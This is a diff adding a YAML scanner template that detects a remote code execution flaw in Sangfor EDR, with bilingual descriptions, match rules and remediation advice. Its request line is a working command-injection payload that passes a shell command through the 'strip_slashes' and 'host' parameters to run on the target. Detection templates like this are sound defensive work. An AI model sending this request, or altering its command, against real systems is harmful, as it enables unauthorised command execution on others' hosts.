@@ -1,0 +1,91 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2277
+CVEId: CNVD-2020-46552
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /tool/log/c.php?strip_slashes=printf&host=nl+c.php
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: $show_input = function($info)
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: $strip_slashes($host)
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: Log Helper
+    Logic: ""
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-77
+CvssScore: "10"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Sangfor EDR - Remote Code Execution
+    Description: |-
+      Sangfor Endpoint Monitoring and Response Platform (EDR) contains a remote code execution vulnerability. An attacker could exploit this vulnerability by constructing an HTTP request which could execute arbitrary commands on the target host.
+      判定依据：响应体包含 $show_input = function($info)；响应体包含 $strip_slashes($host)；响应体包含 Log Helper；状态码 200（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: Sangfor EDR - Remote Code Execution
+  en:
+    Name: Sangfor EDR - Remote Code Execution
+    Description: |-
+      Sangfor Endpoint Monitoring and Response Platform (EDR) contains a remote code execution vulnerability. An attacker could exploit this vulnerability by constructing an HTTP request which could execute arbitrary commands on the target host.
+      Judged with the source POC match semantics: response contains "$show_input = function($info)" and response contains "$strip_slashes($host)" and response contains "Log Helper" and status == 200.
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Sangfor
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.modb.pro/db/144475
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
